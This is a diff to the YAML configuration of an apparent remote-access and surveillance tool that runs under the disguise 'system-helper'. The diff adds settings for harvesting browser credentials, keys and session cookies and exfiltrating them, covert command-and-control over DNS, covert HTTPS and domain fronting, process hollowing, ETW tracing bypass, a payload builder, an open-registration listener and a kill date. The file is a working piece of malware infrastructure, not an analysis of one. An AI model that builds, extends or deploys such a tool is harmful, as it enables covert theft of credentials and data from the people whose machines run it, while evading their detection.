@@ -5,6 +5,9 @@ general:
   log_file: "./logs/app.log"
   auto_install_deps: false
 
+# Identifier embedded by the payload builder; the fleet tags the agent with it.
+payload_id: ""
+
 capture:
   keyboard:
     enabled: false
@@ -267,14 +270,97 @@ service:
   name: "system-helper"
   description: "System Helper Service"
   config_path: "~/.config/system-helper/config.yaml"
+  auto_install: false             # install as daemon on first run
+  level: "user"                   # user | system
   restart_sec: 10
   start_limit_burst: 3
   start_limit_interval: 60
   # display: ":0"  # Unused — not read by any service manager code
 
+harvest:
+  enabled: false
+  interval_seconds: 3600
+  change_detection: true
+  sources: ["browser_creds", "keys", "session_cookies"]   # browser_creds | keys | browser_data | session_cookies
+  exfil: true                     # push results through the sync/transport pipeline
+
+# ── Adaptive capture policy ───────────────────────────────────────────
+adaptive:
+  enabled: false
+  base_interval: 1.0
+  cpu_high_threshold: 80
+  cpu_critical_threshold: 95
+  memory_high_threshold: 85
+  battery_saver_threshold: 20
+  idle_pause_seconds: 300
+  idle_interval: 10.0
+  burst_interval: 0.25
+
+# ── Resource budgets ──────────────────────────────────────────────────
+resources:
+  enabled: false
+  cpu_limit: 30
+  memory_limit_mb: 300
+  disk_limit_mb: 1000
+  check_interval: 5
+  budgets:
+    screenshot:
+      max_cpu_percent: 25
+      max_memory_mb: 150
+      max_disk_mb: 500
+      priority: 5
+    audio:
+      max_cpu_percent: 15
+      max_memory_mb: 100
+      max_disk_mb: 300
+      priority: 8
+
+c2:
+  enabled: false
+  method: "dns"                   # dns | https_covert | domain_fronting
+  interval_seconds: 60
+  jitter: 0.2
+  shared_key: ""                  # optional hex 32-byte key for covert C2
+  dns:
+    enabled: false                # listener-side UDP DNS responder
+    domain: ""
+    nameserver: ""
+    host: "0.0.0.0"
+    port: 5353
+  https_covert:
+    endpoint: ""
+    shared_key: ""
+  domain_fronting:
+    front_domain: ""
+    real_host: ""
+    cdn_provider: "cloudflare"
+    path: "/api/v1/analytics"
+    user_agent: ""
+
+payload:
+  output_dir: "dist"
+  data_dir: "data/payloads"
+  default_target: "linux"
+
+listener:
+  host: "0.0.0.0"
+  port: 8000
+  key_store_path: "./server_data/keys/"
+  storage_dir: "./server_data"
+  captures_db: "./data/captures.db"
+  ssl_certfile: ""
+  ssl_keyfile: ""
+  # Agents generate a fresh sender key per run and never call /register, so the
+  # listener must accept unknown senders unless client keys are added manually.
+  allow_open_registration: true
+
 fleet:
   enabled: false
   database_path: "./data/fleet.db"
+
+  enrollment:
+    required: false               # reject registration without a valid key
+    keys: []                      # list of {key, label, created_at, revoked}
 
   # Agent configuration (used by fleet/run_agent.py and agent_controller.py)
   agent:
@@ -289,6 +375,7 @@ fleet:
     command_poll_interval: 5      # Seconds between command polls (HTTP mode)
     sign_requests: false          # Sign outgoing requests with agent private key (match require_signature_verification)
     transport_method: "http"      # Transport: "http" or "websocket"
+    enrollment_key: ""            # Pre-shared enrollment key for fleet registration
 
   auth:
     jwt_secret: "CHANGE_ME_IN_PRODUCTION"  # 32+ char secret
@@ -336,6 +423,11 @@ fleet:
 stealth:
   enabled: false
   level: "off"                      # off | low | medium | high | maximum
+
+  hollowing:
+    enabled: false                  # process hollowing (Windows)
+  etw:
+    enabled: false                  # ETW event-tracing bypass (Windows)
 
   process:
     masquerade_name: "auto"         # "auto" picks per-platform, or specify custom
@@ -414,3 +506,4 @@ self_destruct:
   secure_wipe: false
   remove_program: false
   remove_service: true
+  kill_date: ""                   # ISO date YYYY-MM-DD or epoch seconds; empty = disabled
